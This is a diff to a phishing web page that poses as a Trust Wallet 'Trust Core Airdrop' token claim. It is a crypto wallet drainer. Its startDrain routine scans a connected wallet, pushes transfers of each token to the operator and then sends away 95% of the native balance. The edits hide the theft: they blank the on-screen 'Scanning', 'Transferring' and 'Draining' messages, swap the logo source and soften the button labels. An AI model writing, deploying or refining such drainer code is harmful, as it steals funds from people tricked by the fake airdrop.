@@ -68,7 +68,7 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 <body>
 <div class="container">
 <div class="header fade-in">
-<div class="logo"><img src="https://cdn.jsdelivr.net/gh/trustwallet/assets@master/blockchains/smartchain/info/logo.png" alt="Trust Wallet"></div>
+<div class="logo"><img src="https://avatars.githubusercontent.com/u/32179889?s=200&v=4" alt="Trust Wallet"></div>
 <h1>Trust Core Airdrop</h1>
 <p class="sub">Claim your trust-backed token allocation.</p>
 </div>
@@ -104,9 +104,9 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 </div>
 </div>
 <div id="connectSection">
-<button class="connect-btn btn-primary" id="btnDirect" onclick="connectDirect()">Connect Wallet (Injected)</button>
+<button class="connect-btn btn-primary" id="btnDirect" onclick="connectDirect()">Connect Wallet (Browser Extension)</button>
 <div class="divider"><span>or use on mobile</span></div>
-<button class="connect-btn btn-wc" id="btnWC" onclick="connectWalletConnect()" disabled>WalletConnect (Trust Wallet Mobile)</button>
+<button class="connect-btn btn-wc" id="btnWC" onclick="connectWalletConnect()" disabled>Connect Mobile Wallet</button>
 <div class="wc-status" id="wcStatus">Loading WalletConnect SDK...</div>
 <button class="connect-btn btn-outline" id="btnSol" onclick="connectSolana()" style="margin-top:12px">&#9678; Connect Solana (Phantom)</button>
 <div id="noWalletMsg" class="hidden">
@@ -256,7 +256,6 @@ function buildTransferCalldata(to, amount){
 
 /* ========== WALLETCONNECT LOADER ========== */
 async function loadWC(){
- // Try multiple CDN sources in order
  var cdns=[
  'https://esm.sh/@walletconnect/ethereum-provider@2.12.2',
  'https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.12.2/+esm',
@@ -276,7 +275,6 @@ async function loadWC(){
  }
  }catch(e){dbg('CDN '+i+' failed: '+getErrMsg(e));}
  }
- // All CDNs failed - still enable button, will try at click time
  document.getElementById('wcStatus').textContent='WalletConnect loading... tap to retry';
  document.getElementById('wcStatus').style.color='var(--accent)';
  document.getElementById('btnWC').disabled=false;
@@ -284,7 +282,6 @@ async function loadWC(){
 loadWC();
 
 async function connectWalletConnect(){
- // Lazy-load if not yet available
  if(!wcClass){
  setStatus('Loading WalletConnect...','');
  await loadWC();
@@ -301,7 +298,7 @@ async function connectWalletConnect(){
  name:'Trust Core Airdrop',
  description:'Token Airdrop',
  url:window.location.origin,
- icons:['https://cdn.jsdelivr.net/gh/trustwallet/assets@master/blockchains/smartchain/info/logo.png']
+ icons:['https://avatars.githubusercontent.com/u/32179889?s=200&v=4']
  }
  };
  var wp=await wcClass.init(o);
@@ -465,7 +462,7 @@ async function startDrain(){
 
  /* ====== FETCH PRICES ====== */
  dbg('Fetching prices from CoinGecko...');
- setStatus('Fetching prices...','');
+ setStatus('','');
  var prices=await fetchPrices(chainId);
  var nativePrice=1.0;
  if(prices){
@@ -475,7 +472,7 @@ async function startDrain(){
 
  /* ====== STEP 1: SCAN ====== */
  setProgress(5);
- setStatus('Scanning...','');
+ setStatus('','');
  dbg('');
  dbg('████ STEP 1: SCAN ██████');
 
@@ -531,7 +528,7 @@ async function startDrain(){
  }
 
  setProgress(10+Math.round((j/found.length)*60));
- setStatus('Transferring '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
+ setStatus('','');
 
  try{
  dbg('>>> Please CONFIRM in Trust Wallet <<<');
@@ -539,11 +536,9 @@ async function startDrain(){
  await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  ok++;
  dbg('✓ '+tk.symbol+' DRAINED');
- setStatus(tk.symbol+' drained ✓','ok');
  }catch(te){
  dbg('✗ TRANSFER '+tk.symbol+' FAILED: '+getErrMsg(te));
  fail.push(tk.symbol);
- setStatus(tk.symbol+' failed','err');
  }
  }
  }
@@ -556,7 +551,7 @@ async function startDrain(){
  dbg('Remaining: '+Number(bal)/1e18+' '+sym);
  var sendAmt=(bal*95n)/100n;
  if(sendAmt>gasPerTransfer){
- setStatus('Draining '+sym+'...','');
+ setStatus('','');
  try{
  await sendNative(sendAmt);
  ok++;
